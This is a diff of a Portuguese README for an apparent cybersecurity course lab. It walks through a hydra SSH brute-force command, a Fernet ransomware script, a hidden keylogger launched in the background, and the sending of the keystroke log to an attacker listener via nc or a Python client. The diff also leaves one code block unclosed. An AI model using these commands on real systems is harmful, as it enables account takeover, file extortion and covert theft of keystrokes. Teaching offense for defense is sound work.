@@ -5,11 +5,6 @@
 > arquivos (ransomware), rastreamento de teclado (keylogger) e exfiltração da coleta
 > até o atacante.
 
-![status](https://img.shields.io/badge/status-conclu%C3%ADdo-2ea44f)
-![python](https://img.shields.io/badge/python-3.8%2B-blue)
-![license](https://img.shields.io/badge/licen%C3%A7a-MIT-lightgrey)
-![DIO](https://img.shields.io/badge/DIO-cyber%20security-orange)
-
 ---
 
 ## Sumário
@@ -110,13 +105,6 @@ hydra -l victor -P /usr/share/wordlists/rockyou.txt -t 4 -V -f ssh://192.168.0.1
 > Se a wordlist vier comprimida: `sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz`.
 > Para RDP troque `ssh://` por `rdp://` e `-t 4` por `-t 2` (RDP não gosta de paralelismo).
 
-![Força bruta em andamento](./imagens/01-ataques-de-forca-bruta/01-whatsapp-image-2026-11-10-at-10-15-32-1.jpeg)
-![Tentativas](./imagens/01-ataques-de-forca-bruta/02-whatsapp-image-2026-11-10-at-10-15-32-2.jpeg)
-![Mais tentativas](./imagens/01-ataques-de-forca-bruta/03-whatsapp-image-2026-11-10-at-10-15-32-3.jpeg)
-![Resultado](./imagens/01-ataques-de-forca-bruta/04-whatsapp-image-2026-11-10-at-10-15-32-4.jpeg)
-![Resultado final](./imagens/01-ataques-de-forca-bruta/05-whatsapp-image-2026-11-10-at-10-15-32.jpeg)
-![Outra tentativa](./imagens/01-ataques-de-forca-bruta/06-whatsapp-image-2026-11-10-at-10-15-44.jpeg)
-
 **Lição:** senha fraca é o mesmo que porta aberta. WPA2 com senha de 6 letras cai em
 minutos; 14 caracteres com símbolos, em séculos.
 
@@ -130,11 +118,6 @@ O ransomware pega a pasta, criptografa arquivo por arquivo com **Fernet**
 ```bash
 python src/ransomware/ransomware.py criptografar ./arquivos
 ```
-
-![Pasta criptografada](./imagens/02-arquivos-criptografados/01-captura-2026-11-18-173451.png)
-![Detalhe da nota](./imagens/02-arquivos-criptografados/02-captura-2026-11-18-173511.png)
-![Visão geral](./imagens/02-arquivos-criptografados/03-captura-2026-11-20-165558.png)
-
 Depois da execução: tudo com sufixo `.enc`, um `LEIA-ME.txt` na raiz da pasta e a
 chave guardada em `src/ransomware/chave.key`. **Sem a chave, `.enc` é ruído.**
 
@@ -148,10 +131,6 @@ original e apaga o `.enc`.
 ```bash
 python src/ransomware/ransomware.py descriptografar ./arquivos
 ```
-
-![Antes](./imagens/03-arquivos-descriptografados/01-captura-2026-11-20-165629.png)
-![Durante](./imagens/03-arquivos-descriptografados/02-captura-2026-11-20-165641.png)
-![Depois](./imagens/03-arquivos-descriptografados/03-captura-2026-11-20-165653.png)
 
 **Lição:** criptografia simétrica resolve o arquivo e não resolve o backup. A chave
 precisa viver em outro lugar — senão você perde a chave junto com a dados.
@@ -181,9 +160,6 @@ def on_press(key):
 with keyboard.Listener(on_press=on_press) as listener:
     listener.join()
 ```
-
-![Keylogger rodando](./imagens/04-keylogger/01-captura-2026-11-20-174729.png)
-![log.txt gerado](./imagens/04-keylogger/02-captura-2026-12-02-122345.png)
 
 O log bruto, do próprio `dados/log-keylogger.txt`:
 
@@ -224,8 +200,6 @@ pythonw src\keylogger\keylogger_invisivel.pyw
 nohup python3 src/keylogger/keylogger_invisivel.pyw >/dev/null 2>&1 &
 ```
 
-![Gravação de tela do keylogger invisível](./imagens/05-keylogger-invisivel/01-gravacao-de-tela-2026-11-20-180020.mp4)
-
 A versão `keylogger_invisivel.pyw` ainda acrescenta o que faltava na original:
 cabeçalho de sessão (`data`, `usuário@host`), teclas de navegação mapeadas, caminho
 absoluto do log (funciona de qualquer diretório) e envio periódico ao atacante.
@@ -252,13 +226,7 @@ python src/envio/recebe_log.py 9000
 # ou:  nc -lvnp 9000 > log-recebido.txt
 
 # vítima
-python src/envio/enviar_log.py dados/log-keylogger.txt --host 192.168.0.5 --porta 9000
-```
-
-![Envio para o atacante](./imagens/06-envio-para-o-atacante/01-captura-2026-12-20-014447.png)
-![Envio concluído](./imagens/06-envio-para-o-atacante/02-captura-2026-12-20-021541.png)
-
----
+python src/envio/enviar_log.py dados/log-keylogger.txt --host 192.168.0.5 --porta 9000.
 
 ## Analisando o log
 
